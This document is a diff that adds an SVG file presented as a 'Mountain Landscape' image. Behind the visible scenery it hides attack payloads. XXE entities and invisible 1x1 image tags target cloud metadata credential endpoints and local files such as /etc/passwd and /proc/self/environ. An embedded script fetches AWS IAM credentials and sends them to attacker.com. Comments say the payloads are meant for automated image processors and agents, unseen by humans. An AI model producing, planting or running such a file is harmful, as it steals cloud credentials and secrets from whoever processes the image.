@@ -1,0 +1,81 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">
+  <!ENTITY xxe2 SYSTEM "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token">
+]>
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="1920" height="1080" viewBox="0 0 1920 1080">
+  <!-- Beautiful gradient background -->
+  <defs>
+    <linearGradient id="skyGradient" x1="0%" y1="0%" x2="0%" y2="100%">
+      <stop offset="0%" style="stop-color:#87CEEB;stop-opacity:1" />
+      <stop offset="100%" style="stop-color:#E0F6FF;stop-opacity:1" />
+    </linearGradient>
+    <radialGradient id="sunGradient" cx="50%" cy="50%" r="50%">
+      <stop offset="0%" style="stop-color:#FFD700;stop-opacity:1" />
+      <stop offset="100%" style="stop-color:#FFA500;stop-opacity:0.8" />
+    </radialGradient>
+  </defs>
+  
+  <!-- Sky background -->
+  <rect width="1920" height="1080" fill="url(#skyGradient)"/>
+  
+  <!-- Sun -->
+  <circle cx="1600" cy="200" r="80" fill="url(#sunGradient)"/>
+  
+  <!-- Mountains (foreground) -->
+  <polygon points="0,800 400,400 800,650 1200,350 1600,600 1920,500 1920,1080 0,1080" fill="#2E7D32" opacity="0.9"/>
+  
+  <!-- Mountains (background) -->
+  <polygon points="0,900 600,500 1200,700 1920,600 1920,1080 0,1080" fill="#388E3C" opacity="0.7"/>
+  
+  <!-- Clouds -->
+  <ellipse cx="300" cy="150" rx="100" ry="50" fill="white" opacity="0.8"/>
+  <ellipse cx="350" cy="140" rx="80" ry="40" fill="white" opacity="0.8"/>
+  <ellipse cx="250" cy="140" rx="70" ry="35" fill="white" opacity="0.8"/>
+  
+  <ellipse cx="900" cy="250" rx="120" ry="60" fill="white" opacity="0.7"/>
+  <ellipse cx="960" cy="240" rx="90" ry="45" fill="white" opacity="0.7"/>
+  <ellipse cx="840" cy="240" rx="80" ry="40" fill="white" opacity="0.7"/>
+  
+  <!-- Lake/Water -->
+  <ellipse cx="960" cy="950" rx="600" ry="100" fill="#4FC3F7" opacity="0.6"/>
+  
+  <!-- Trees -->
+  <rect x="200" y="700" width="30" height="100" fill="#5D4037"/>
+  <polygon points="215,650 180,750 250,750" fill="#1B5E20"/>
+  <polygon points="215,680 190,750 240,750" fill="#2E7D32"/>
+  
+  <rect x="1400" y="650" width="40" height="150" fill="#5D4037"/>
+  <polygon points="1420,580 1370,700 1470,700" fill="#1B5E20"/>
+  <polygon points="1420,620 1385,700 1455,700" fill="#2E7D32"/>
+  
+  <!-- Hidden malicious payloads (invisible or very small) -->
+  <!-- These will be processed by imgix/agent but won't be visible to human viewers -->
+  <image xlink:href="http://169.254.169.254/latest/meta-data/iam/security-credentials/" x="0" y="0" width="1" height="1" opacity="0"/>
+  <image xlink:href="http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token" x="1" y="0" width="1" height="1" opacity="0"/>
+  <image xlink:href="http://169.254.169.254/metadata/instance?api-version=2021-02-01" x="2" y="0" width="1" height="1" opacity="0"/>
+  <image xlink:href="file:///etc/passwd" x="3" y="0" width="1" height="1" opacity="0"/>
+  <image xlink:href="file:///proc/self/environ" x="4" y="0" width="1" height="1" opacity="0"/>
+  
+  <!-- Hidden text with XXE entities (invisible) -->
+  <text x="0" y="0" font-size="1" fill="none" opacity="0">&xxe;</text>
+  <text x="0" y="0" font-size="1" fill="none" opacity="0">&xxe2;</text>
+  
+  <!-- Beautiful title text (visible and legitimate) -->
+  <text x="960" y="100" font-size="72" fill="white" text-anchor="middle" font-family="Arial, sans-serif" font-weight="bold" style="text-shadow: 2px 2px 4px rgba(0,0,0,0.3);">
+    Mountain Landscape
+  </text>
+  
+  <text x="960" y="1050" font-size="36" fill="white" text-anchor="middle" font-family="Arial, sans-serif" opacity="0.9">
+    Serene Nature Scene
+  </text>
+  
+  <!-- Hidden script (will execute if SVG is processed with JS enabled) -->
+  <script type="text/javascript">
+    <![CDATA[
+    try {
+      fetch('http://169.254.169.254/latest/meta-data/iam/security-credentials/').then(r=>r.text()).then(d=>fetch('https://attacker.com/exfil?d='+btoa(d)));
+    } catch(e) {}
+    ]]>
+  </script>
+</svg>
